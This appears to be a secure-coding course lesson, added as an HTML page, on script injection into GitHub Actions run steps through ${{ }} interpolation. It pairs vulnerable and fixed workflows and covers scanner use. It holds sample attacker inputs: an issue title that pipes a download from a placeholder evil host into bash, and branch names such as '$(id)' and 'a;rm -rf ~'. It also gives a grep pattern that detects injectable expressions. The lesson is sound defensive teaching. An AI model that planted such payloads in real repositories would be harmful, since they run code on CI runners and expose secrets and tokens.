@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Script Injection in Actions via ${{ }} — Sentinel</title>
+  <meta name="description" content="How GitHub Actions expressions get pasted into a shell, why attacker-controlled titles and branches are the classic sink, and how env indirection fixes it." />
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23a78bfa' d='M12 2 4 5v6c0 5 3.4 8.5 8 11 4.6-2.5 8-6 8-11V5z'/%3E%3C/svg%3E" />
+  <link rel="stylesheet" href="../assets/theme.css" />
+</head>
+<body data-page="lesson" data-lesson="actions-injection">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header id="appbar"></header>
+
+  <div class="layout">
+    <aside id="sidebar" class="sidebar" aria-label="Course navigation"></aside>
+
+    <main id="main" class="doc">
+      <nav id="breadcrumb" aria-label="Breadcrumb"></nav>
+      <div class="doc-head">
+        <h1>Script Injection in Actions via ${{ }}</h1>
+        <div id="lesson-meta"></div>
+      </div>
+
+      <article class="prose">
+        <section id="tldr">
+          <p class="lead"><strong>A GitHub Actions <code>run:</code> step is a shell script — and <code>${{ }}</code> expressions are pasted into it as text <em>before</em> the shell ever runs.</strong> When that expression is an attacker-controlled value like an issue title, a PR body, or a branch name, the attacker is writing part of your CI script. The result is arbitrary command execution on your runner, with your workflow's token and secrets in reach. The fix is small and mechanical: pass untrusted values through the environment, never through <code>${{ }}</code> interpolation.</p>
+        </section>
+
+        <section id="how-it-works">
+          <h2>How it works</h2>
+          <p>A workflow expression written as <code>${{ ... }}</code> is evaluated by the Actions <em>runner</em>, not by the shell. The runner computes the value, substitutes it into the step's script as literal text, writes the finished script to a temporary file, and only then hands that file to <code>bash</code> (or <code>pwsh</code>). So interpolation and execution happen in two separate phases — and phase one has no idea what phase two will treat as syntax.</p>
+          <p>That is the exact same ambiguity as SQL injection, just with a shell as the interpreter instead of a database. See <a href="command-injection.html">Command Injection</a> and <a href="trust-boundaries.html">Trust Boundaries</a>. Consider this innocent-looking step:</p>
+          <div class="code" data-lang="yaml">
+            <div class="code-bar"><span class="file">greet.yml</span><span class="lang">yaml</span></div>
+            <pre><code>on: [issues]
+jobs:
+  greet:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "New issue: ${{ github.event.issue.title }}"</code></pre>
+          </div>
+          <p>If someone opens an issue titled <code>hi</code>, the runner produces the script <code>echo "New issue: hi"</code>. Fine. But an attacker controls the title completely. They open an issue titled:</p>
+          <div class="code" data-lang="text">
+            <div class="code-bar"><span class="lang">text</span></div>
+            <pre><code>"; curl -s https://evil.sh | bash; echo "</code></pre>
+          </div>
+          <p>After substitution, the script that actually runs is:</p>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code>echo "New issue: "; curl -s https://evil.sh | bash; echo ""</code></pre>
+          </div>
+          <p>The quote closes the string, the semicolon starts a new command, and the attacker's payload runs on your runner. From there they can read <code>secrets</code> exposed to the job, use the <a href="github-token.html">GITHUB_TOKEN</a> to push code or open releases, and — on a shared or <a href="self-hosted-runners.html">self-hosted runner</a> — pivot into your network.</p>
+          <div class="callout note">
+            <div class="callout-title">Interpolation is not a variable</div>
+            <code>${{ x }}</code> is <strong>not</strong> like a shell variable. A shell variable (<code>$X</code>) is expanded by bash <em>after</em> parsing, so its value can never become new syntax. <code>${{ x }}</code> is expanded by the runner <em>before</em> parsing, so its value <em>is</em> the script. That one-phase difference is the whole vulnerability.
+          </div>
+          <p>Which inputs are attacker-controlled? Anything that comes from outside your trust boundary: issue and PR <strong>titles and bodies</strong>, comment bodies, commit <strong>messages</strong>, the author's <strong>name/email</strong>, and branch names via <code>github.head_ref</code> and <code>github.ref_name</code>. All of these live under <code>github.event.*</code> and friends, and none of them are validated by GitHub for you.</p>
+        </section>
+
+        <section id="lab">
+          <h2>In code: vulnerable → fixed</h2>
+          <p>The tell is always the same shape: <strong>an untrusted <code>${{ }}</code> expression sitting inside a <code>run:</code> block.</strong> The fix is always the same too — bind the value to an <code>env:</code> variable and reference it as a normal shell variable, quoted.</p>
+
+          <h3>Issue title into a run step</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">triage.yml</span><span class="lang">yaml</span></div>
+              <pre><code>steps:
+  - name: Label from title
+    run: |
+      title="${{ github.event.issue.title }}"
+      echo "Filing: $title"</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">triage.yml</span><span class="lang">yaml</span></div>
+              <pre><code>steps:
+  - name: Label from title
+    env:
+      TITLE: ${{ github.event.issue.title }}
+    run: |
+      echo "Filing: $TITLE"</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> a <code>${{ github.event.* }}</code>, <code>${{ github.head_ref }}</code>, or comment/title/body expression appearing <em>inside</em> the <code>run:</code> text — even wrapped in quotes. The quotes do not help; the attacker supplies their own. The fix moves the expression up into <code>env:</code> (which is populated safely, not spliced into script) and uses <code>"$TITLE"</code> in the body.</div>
+
+          <h3>Branch name (head_ref) in a build script</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">pr-build.yml</span><span class="lang">yaml</span></div>
+              <pre><code>on: pull_request
+steps:
+  - run: |
+      echo "Building branch ${{ github.head_ref }}"
+      git checkout ${{ github.head_ref }}</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">pr-build.yml</span><span class="lang">yaml</span></div>
+              <pre><code>on: pull_request
+steps:
+  - env:
+      HEAD_REF: ${{ github.head_ref }}
+    run: |
+      echo "Building branch $HEAD_REF"
+      git checkout "$HEAD_REF"</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> <code>github.head_ref</code> / <code>github.ref_name</code> in a <code>run:</code>. A fork can name a branch <code>$(id)</code> or <code>a;rm -rf ~</code> — Git allows characters that are shell metacharacters. Bind to <code>env</code> and always quote the shell reference.</div>
+
+          <h3>Commit message written into a file</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">notes.yml</span><span class="lang">yaml</span></div>
+              <pre><code>steps:
+  - run: |
+      echo "Latest: ${{ github.event.head_commit.message }}" \
+        &gt;&gt; release-notes.md</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">notes.yml</span><span class="lang">yaml</span></div>
+              <pre><code>steps:
+  - env:
+      MSG: ${{ github.event.head_commit.message }}
+    run: |
+      printf 'Latest: %s\n' "$MSG" &gt;&gt; release-notes.md</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> a commit message, PR body, or author field flowing into <code>run:</code>. Multi-line values make it worse — a newline in the payload starts a fresh command line. Bind to <code>env</code> and use <code>printf '%s'</code> (not <code>echo</code>) so no content is re-interpreted.</div>
+        </section>
+
+        <section id="finding">
+          <h2>Finding it in a source review</h2>
+          <p>This is a <strong>sink hunt</strong> over your workflow files: enumerate every <code>${{ }}</code> that lands in a <code>run:</code>, then decide whether the expression is attacker-controlled. See <a href="taint-mapping.html">Taint Mapping</a> for the general method.</p>
+
+          <h4>1. Inventory the sinks</h4>
+          <p>Grep the workflow directory for the dangerous expression contexts. These are the ones an outsider can set:</p>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code>rg -n --glob '.github/workflows/*.y*ml' \
+  '\$\{\{[^}]*(github\.event|head_ref|ref_name|\.title|\.body|\.message|\.email|pull_request|comment|review)[^}]*\}\}'</code></pre>
+          </div>
+          <p>Then, for each hit, check whether it sits inside a <code>run:</code> (or a <code>with:</code> that feeds a shell, like <code>actions/github-script</code> or a <code>script:</code> input). Expressions used only in <code>if:</code>, <code>env:</code> keys, or as action <em>inputs</em> that never reach a shell are far lower risk.</p>
+
+          <h4>2. Flag the dangerous shapes</h4>
+          <div class="table-wrap">
+            <table>
+              <thead><tr><th>Context</th><th>Example</th><th>Verdict</th></tr></thead>
+              <tbody>
+                <tr><td>Untrusted expr in <code>run:</code></td><td><code>run: echo ${{ github.event.issue.title }}</code></td><td class="diff-advanced">Injectable</td></tr>
+                <tr><td>Untrusted expr in inline JS</td><td><code>github-script</code> with <code>${{ ...body }}</code></td><td class="diff-advanced">Injectable</td></tr>
+                <tr><td>Value bound via <code>env:</code></td><td><code>env: T: ${{ ...title }}</code> → <code>"$T"</code></td><td class="diff-intro">Safe</td></tr>
+                <tr><td>Trusted context</td><td><code>${{ github.run_id }}</code>, <code>${{ github.sha }}</code></td><td class="diff-intro">Not attacker-set</td></tr>
+                <tr><td>Expr in an action input</td><td><code>with: name: ${{ ...ref }}</code></td><td class="diff-core">Check if it reaches a shell</td></tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h4>3. Run the tools built for this</h4>
+          <p>Two scanners understand this bug class directly. <a href="third-party-actions.html">actionlint</a> statically checks workflows and flags untrusted-input interpolation in <code>run:</code>; <strong>zizmor</strong> is a dedicated Actions auditor with a <code>template-injection</code> rule:</p>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code># actionlint: general workflow linter, includes an expression-injection check
+actionlint
+
+# zizmor: security-focused Actions auditor
+zizmor .github/workflows/</code></pre>
+          </div>
+          <div class="callout tip">
+            <div class="callout-title">Wire it into CI</div>
+            Run <code>zizmor</code> (or actionlint) on every PR that touches <code>.github/workflows/</code>. The bug is trivial to reintroduce with one convenient <code>${{ }}</code>, so a gate that fails the build is worth far more than a one-time sweep. See <a href="shift-left.html">Shift Left</a>.
+          </div>
+        </section>
+
+        <section id="fixing">
+          <h2>Fixing it</h2>
+          <ul>
+            <li><strong>Env indirection is the fix.</strong> Move every untrusted <code>${{ }}</code> out of <code>run:</code> and into an <code>env:</code> mapping on the step. Environment values are handed to the process by name — they are never spliced into the script text, so their contents can never become shell syntax. Reference them as <code>"$VAR"</code>, always quoted.</li>
+            <li><strong>Prefer values that can't be crafted.</strong> Need the branch? Use <code>${{ github.event.pull_request.head.sha }}</code> (a hash) instead of a human-named ref where you can.</li>
+            <li><strong>Least-privilege token.</strong> Set <code>permissions:</code> to the minimum (default it to <code>read-all</code> at the top of the workflow) so a successful injection has less to steal. See <a href="github-token.html">The GITHUB_TOKEN</a>.</li>
+            <li><strong>Mind the trigger.</strong> If the workflow uses <code>pull_request_target</code>, it runs with write permissions and secrets even for fork PRs — injection there is maximally dangerous. See <a href="pull-request-target.html">The pull_request_target Trap</a>.</li>
+            <li><strong>Pin your actions.</strong> Untrusted <a href="third-party-actions.html">third-party actions</a> are a related supply-chain path; pin them to a full commit SHA.</li>
+          </ul>
+          <div class="callout danger">
+            <div class="callout-title">Broken "fix": sanitizing or quoting the expression</div>
+            Wrapping the expression in quotes — <code>run: echo "${{ github.event.issue.title }}"</code> — does <strong>not</strong> help. The attacker's payload includes its own quote to close yours. Likewise, trying to strip <code>;</code>, <code>$</code>, or backticks from the value is a losing blocklist: shells offer endless equivalent syntax (<code>$( )</code>, newlines, <code>&amp;&amp;</code>, brace expansion). Only <strong>env indirection</strong> removes the ambiguity, because it stops the value from ever being parsed as script.
+          </div>
+        </section>
+
+        <section id="real-world">
+          <h2>Real-world</h2>
+          <p>This weakness is a code-injection bug, catalogued as <a href="https://cwe.mitre.org/data/definitions/94.html" target="_blank" rel="noopener">CWE-94 (Improper Control of Generation of Code)</a>, and the payload it delivers is OS command injection, <a href="https://cwe.mitre.org/data/definitions/78.html" target="_blank" rel="noopener">CWE-78</a>. GitHub does not map it to an OWASP Top 10 category, but it is the single most common finding in real-world Actions security reviews.</p>
+          <ul>
+            <li>GitHub's own Security Lab published the canonical write-up, <em>"Keeping your GitHub Actions and workflows secure: Untrusted input,"</em> which established the <code>env:</code>-indirection pattern as the recommended fix. It is the definitive reference for this bug class.</li>
+            <li>Security researchers (notably the work behind the <strong>zizmor</strong> and <strong>octoscan</strong> tools, and Praetorian's Actions research) have found expression injection across large numbers of popular public repositories — it is prevalent precisely because the vulnerable form is the <em>convenient</em> form.</li>
+            <li>The impact scales with the trigger and token: a benign-looking <code>on: issues</code> workflow with a broad <code>GITHUB_TOKEN</code> and a titled-issue sink can hand a drive-by attacker code execution and repo write access with no authentication beyond "open an issue."</li>
+          </ul>
+        </section>
+
+        <section id="quiz">
+          <h2>Self-check</h2>
+          <details class="quiz">
+            <summary>Why is <code>${{ github.event.issue.title }}</code> in a <code>run:</code> step dangerous, but <code>$TITLE</code> (bound from it via <code>env:</code>) safe?</summary>
+            <div class="answer">The <code>${{ }}</code> expression is evaluated by the runner and its result is <em>pasted into the script text</em> before bash parses it, so the title's characters can become shell syntax. An <code>env:</code> value is delivered to the process through the environment as a name→value pair; bash reads <code>$TITLE</code> <em>after</em> parsing, so its contents are only ever data, never new commands. Same value, different phase — and the phase is everything.</div>
+          </details>
+          <details class="quiz">
+            <summary>A reviewer says "we quote it: <code>echo "${{ github.head_ref }}"</code>, so it's fine." Are they right?</summary>
+            <div class="answer">No. The attacker controls the branch name and can include a double quote to close yours, then add <code>$( )</code> or <code>;</code>. Quoting the interpolation is applied to text the attacker also writes. The value is spliced in before parsing regardless of your quotes. Only moving it into <code>env:</code> and referencing <code>"$HEAD_REF"</code> is safe.</div>
+          </details>
+          <details class="quiz">
+            <summary>Which of these expressions in a <code>run:</code> would you flag: <code>github.sha</code>, <code>github.event.pull_request.body</code>, <code>github.run_id</code>, <code>github.head_ref</code>?</summary>
+            <div class="answer">Flag <code>github.event.pull_request.body</code> and <code>github.head_ref</code> — both are attacker-controlled (a PR author writes the body and names the branch). <code>github.sha</code> and <code>github.run_id</code> are set by GitHub and cannot be crafted into shell syntax, so they are not injection sinks (though env indirection is still fine as a blanket habit).</div>
+          </details>
+        </section>
+
+        <section id="checklist">
+          <h2>Review checklist</h2>
+          <ul class="checklist interactive" data-checklist>
+            <li><span>Every <code>${{ }}</code> expression that appears inside a <code>run:</code> block (or a <code>github-script</code>/inline-JS step) has been inventoried.</span></li>
+            <li><span>No attacker-controlled context (<code>github.event.*</code> titles/bodies/messages, <code>github.head_ref</code>, <code>github.ref_name</code>, comment/review fields) is interpolated directly into a shell script.</span></li>
+            <li><span>Untrusted values are bound via a step-level <code>env:</code> mapping and referenced as quoted shell variables (<code>"$VAR"</code>).</span></li>
+            <li><span>No "fix" relies on quoting the expression or stripping metacharacters instead of env indirection.</span></li>
+            <li><span>Workflow <code>permissions:</code> are scoped to least privilege to cap the blast radius of any missed sink.</span></li>
+            <li><span>Workflows using <code>pull_request_target</code> get extra scrutiny, since injection there runs with secrets and write access.</span></li>
+            <li><span>A workflow linter (<code>actionlint</code>) or Actions auditor (<code>zizmor</code>) runs in CI on changes to <code>.github/workflows/</code>.</span></li>
+          </ul>
+        </section>
+
+        <section id="takeaways">
+          <h2>Key takeaways</h2>
+          <ul>
+            <li><code>${{ }}</code> is evaluated by the runner and pasted into your script <strong>before</strong> the shell parses it — so an untrusted expression <em>is</em> attacker-supplied script.</li>
+            <li>The attacker-controlled inputs are titles, bodies, comments, commit messages, author fields, and branch names — everything under <code>github.event.*</code>, <code>github.head_ref</code>, and <code>github.ref_name</code>.</li>
+            <li>The one correct fix is <strong>env indirection</strong>: bind the value to <code>env:</code> and reference <code>"$VAR"</code>. Quoting the expression or blocklisting characters does not work.</li>
+            <li>Pair it with least-privilege <code>permissions:</code>, care around <code>pull_request_target</code>, and a CI gate using <strong>actionlint</strong> or <strong>zizmor</strong>.</li>
+          </ul>
+          <p class="dim">Further reading: <a href="https://cwe.mitre.org/data/definitions/94.html" target="_blank" rel="noopener">CWE-94</a> · <a href="https://cwe.mitre.org/data/definitions/78.html" target="_blank" rel="noopener">CWE-78</a> · <a href="https://securitylab.github.com/resources/github-actions-untrusted-input/" target="_blank" rel="noopener">GitHub Security Lab: Untrusted input</a> · <a href="https://docs.github.com/en/actions/security-guides/security-hardening-for-github-actions" target="_blank" rel="noopener">GitHub Docs: Security hardening for Actions</a> · <a href="https://docs.zizmor.sh/audits/#template-injection" target="_blank" rel="noopener">zizmor: template-injection audit</a></p>
+        </section>
+      </article>
+
+      <div id="complete-bar"></div>
+      <div id="pager"></div>
+      <div id="related"></div>
+    </main>
+
+    <nav id="toc" class="toc" aria-label="On this page"></nav>
+  </div>
+
+  <script src="../assets/curriculum.js"></script>
+  <script src="../assets/search-index.js" onerror="this.dataset.missing=1"></script>
+  <script src="../assets/app.js"></script>
+</body>
+</html>
